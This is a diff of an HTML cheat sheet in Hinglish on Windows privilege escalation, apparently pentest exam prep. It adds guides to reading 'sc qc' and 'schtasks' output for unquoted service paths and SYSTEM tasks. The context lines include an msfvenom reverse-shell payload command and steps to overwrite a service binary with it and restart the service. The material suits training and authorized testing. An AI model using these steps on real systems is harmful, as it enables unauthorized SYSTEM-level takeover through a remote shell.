@@ -14152,7 +14152,18 @@ REM   (Kali) msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f 
 REM   (target, transfer ke baad) copy /y C:\Users\Public\shell.exe "&lt;PathName-from-sc-qc&gt;"
 sc stop VulnService &amp;&amp; sc start VulnService
 REM RESTORE: copy /y C:\Windows\Temp\svc-orig.exe "%ORIGBIN%" (upar svc-backup.txt se parse kiya) phir restart karo.
-</code></pre></details><details id="ref-13-3-scheduled-tasks-autoruns"><summary>📋 13.4 Scheduled Tasks &amp; Autoruns</summary><p><b>Check karo:</b> SYSTEM ya kisi privileged account se chalne wale tasks aur autoruns. <b>Padho:</b> executable, script, arguments aur working directory. <b>Signal:</b> privileged trigger jo aisi cheez ki taraf ishara kare jise tum likh sakte ho.</p><blockquote><p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ jab SYSTEM/high-privileged target writable ho · <code>[REQ:LOCAL_SHELL] [REQ:WRITE_ACCESS] [REQ:TRIGGER]</code></p></blockquote><p><code>[WIN:TASK]</code></p><pre class="ref-code"><code class="language-cmd"># Bina filter ke schtasks HAR task verbosely dump karta hai — SYSTEM tasks ke liye filter karo:
+</code></pre><h3><code>sc qc</code> output kaise padhein</h3><pre class="ref-code"><code class="language-text">[SC] QueryServiceConfig SUCCESS
+
+SERVICE_NAME: VulnSvc
+        TYPE               : 10  WIN32_OWN_PROCESS
+        START_TYPE         : 2   AUTO_START
+        ERROR_CONTROL      : 1   NORMAL
+        BINARY_PATH_NAME   : C:\Program Files\Vuln App\service.exe --config C:\ProgramData\vuln.ini
+        LOAD_ORDER_GROUP   :
+        TAG                : 0
+        DISPLAY_NAME       : Vuln Service
+        DEPENDENCIES       : RpcSs
+        SERVICE_START_NAME : LocalSystem</code></pre><p><strong>Chaaro fields jo path decide karte hain:</strong></p><ul><li><code>BINARY_PATH_NAME</code> — asal me kya chalta hai. Pehle arguments hatao (<code>--config ...</code> path ka hissa nahi hai), phir check karo: path quoted hai kya? Spaces wala unquoted path (<code>C:\Program Files\Vuln App\service.exe</code>) Windows ko pehle <code>C:\Program.exe</code>, phir <code>C:\Program Files\Vuln.exe</code> try karwata hai, asal binary se pehle — writable earlier segment hi privesc path hai. Quoted hai, ya spaces nahi hain, to ye trick dead hai; uske badle binary aur directory ACLs <code>icacls</code> se check karo (13.11).</li><li><code>SERVICE_START_NAME</code> — kis ke roop me chalta hai. <code>LocalSystem</code> matlab SYSTEM, yahi prize hai. Named service account (<code>DOMAIN\svc_backup</code>) us identity tak lateral move hai. Low-privilege user account privesc ke liye aam taur par dead end hai.</li><li><code>START_TYPE</code> — kab chalta hai, yahi tumhara trigger hai. <code>AUTO_START</code> boot par chalta hai, to reboot use trigger karega. <code>DEMAND_START</code> sirf start karne par chalta hai, to start permission ya natural trigger chahiye. <code>DISABLED</code> chalega hi nahi — park kar do.</li><li><code>DEPENDENCIES</code> — woh services jo pehle start honi chahiye; sirf tab kaam ki jab dependency hi chain ki writable ya stoppable kadi ho.</li></ul><p><strong>Signal reading:</strong> <code>SERVICE_START_NAME : LocalSystem</code> plus binary ya directory jo tum likh sakte ho, ya unquoted path jiska earlier segment writable ho, ye privesc path hai. Low-privilege account se chalta hai to zyada se zyada lateral movement hai, ACLs kuch bhi kahen. Kuch replace karne se pehle binary aur uski directory par <code>icacls</code> se ACLs validate karo (13.11), aur original ka backup lo.</p></details><details id="ref-13-3-scheduled-tasks-autoruns"><summary>📋 13.4 Scheduled Tasks &amp; Autoruns</summary><p><b>Check karo:</b> SYSTEM ya kisi privileged account se chalne wale tasks aur autoruns. <b>Padho:</b> executable, script, arguments aur working directory. <b>Signal:</b> privileged trigger jo aisi cheez ki taraf ishara kare jise tum likh sakte ho.</p><blockquote><p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ jab SYSTEM/high-privileged target writable ho · <code>[REQ:LOCAL_SHELL] [REQ:WRITE_ACCESS] [REQ:TRIGGER]</code></p></blockquote><p><code>[WIN:TASK]</code></p><pre class="ref-code"><code class="language-cmd"># Bina filter ke schtasks HAR task verbosely dump karta hai — SYSTEM tasks ke liye filter karo:
 Get-ScheduledTask | Where-Object {$_.Principal.UserId -notlike "*$env:USERNAME"} |  # woh tasks jo tumhare roop me NAHI chal rahe — service accounts samet
   Select-Object TaskName,TaskPath,State,@{n='RunAs';e={$_.Principal.UserId}}
 schtasks /query /fo LIST /v
@@ -14163,7 +14174,28 @@ reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce
 reg query HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v Userinit
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v Shell
-</code></pre><p>Check karo:</p><ul><li>[ ] SYSTEM task</li><li>[ ] Writable executable/script</li><li>[ ] Writable working directory</li><li>[ ] DLL/module load</li><li>[ ] User-controlled arguments</li><li>[ ] Startup/logon trigger</li><li>[ ] Registry autorun binary writable hai</li></ul></details><details id="ref-13-18-registry-alwaysinstallelevated"><summary>📋 13.5 Registry &amp; AlwaysInstallElevated</summary><p><b>Check karo:</b> dono hives me installer policy, autorun aur Winlogon values, aur writable registry keys jo privileged process use karta hai. <b>Padho:</b> AlwaysInstallElevated ke liye HKCU <b>aur</b> HKLM dono 1 hone chahiye. <b>Signal:</b> woh value jo tum badal sako aur privileged process us par action le.</p><pre class="ref-code"><code class="language-cmd">REM ── ALWAYSINSTALLELEVATED ──────────────────────────────────────
+</code></pre><p>Check karo:</p><ul><li>[ ] SYSTEM task</li><li>[ ] Writable executable/script</li><li>[ ] Writable working directory</li><li>[ ] DLL/module load</li><li>[ ] User-controlled arguments</li><li>[ ] Startup/logon trigger</li><li>[ ] Registry autorun binary writable hai</li></ul><h3><code>schtasks /query /fo LIST /v</code> output kaise padhein</h3><pre class="ref-code"><code class="language-text">TaskName:                             \VulnTask
+Next Run Time:                        12/13/2026 9:00:00 AM
+Status:                               Ready
+Logon Mode:                           Interactive/Background
+Last Run Time:                        12/12/2026 9:00:00 AM
+Last Result:                          0
+Author:                               ACCESS\Administrator
+Task To Run:                          C:\Program Files\Vuln App\task.exe --check
+Start In:                             C:\Program Files\Vuln App
+Comment:                              N/A
+Scheduled Task State:                 Enabled
+Idle Time:                            Disabled
+Power Management:                     Stop On Battery Mode, No Start On Batteries
+Run As User:                          SYSTEM
+Delete Task If Not Rescheduled:       Disabled
+Stop Task If Runs X Hours and X Mins: 72:00:00
+Schedule:                             Scheduling data is not available in this format.
+Schedule Type:                        Daily
+Start Time:                           9:00:00 AM
+Start Date:                           12/1/2026
+End Date:                             N/A
+Days:                                 Every 1 day(s)</code></pre><p><strong>Woh fields jo path decide karte hain:</strong></p><ul><li><code>TaskName</code> — woh naam jisse tum trigger karte ho aur refer karte ho, yahan <code>\VulnTask</code>.</li><li><code>Task To Run</code> — asal me kya chalta hai. Arguments hatao, phir binary aur uski directory <code>icacls</code> se check karo (13.11). <code>Start In</code> working directory hai — writable working directory DLL ya config plant ki jagah ho sakti hai, binary khud locked down ho tab bhi.</li><li><code>Run As User</code> — kis ke roop me chalta hai. <code>SYSTEM</code> ya <code>Administrator</code> prize hai; named service account lateral move hai; tumhara apna user koi escalation hi nahi hai.</li><li><code>Schedule Type</code>, <code>Start Time</code>, <code>Next Run Time</code> aur <code>Status</code> — kab chalta hai, yahi tumhara trigger hai. <code>Status: Ready</code> aur paas ka Next Run Time matlab wait karna kaam karega. Permission hai to wait karne ke badle abhi trigger karo: <code>schtasks /run /tn "\VulnTask"</code>. <code>Status: Disabled</code> ya trigger mahino door hai to park kar do, jab tak on demand na chala sako.</li></ul><p><strong>Signal reading:</strong> <code>Run As User: SYSTEM</code> plus task binary, script ya directory jo tum likh sakte ho, ye privesc path hai — write ko <code>icacls</code> se prove karo (13.11), original ka backup lo, replace ya plant karo, phir <code>schtasks /run</code> se trigger karo ya schedule ka wait karo. Tumhare apne user se chalta hai, ya binary aur directory locked down hain, to enumerate karte raho.</p></details><details id="ref-13-18-registry-alwaysinstallelevated"><summary>📋 13.5 Registry &amp; AlwaysInstallElevated</summary><p><b>Check karo:</b> dono hives me installer policy, autorun aur Winlogon values, aur writable registry keys jo privileged process use karta hai. <b>Padho:</b> AlwaysInstallElevated ke liye HKCU <b>aur</b> HKLM dono 1 hone chahiye. <b>Signal:</b> woh value jo tum badal sako aur privileged process us par action le.</p><pre class="ref-code"><code class="language-cmd">REM ── ALWAYSINSTALLELEVATED ──────────────────────────────────────
 reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 REM PRE-CHECK: MSI ke elevate hone se pehle DONO hives 0x1 hone chahiye.
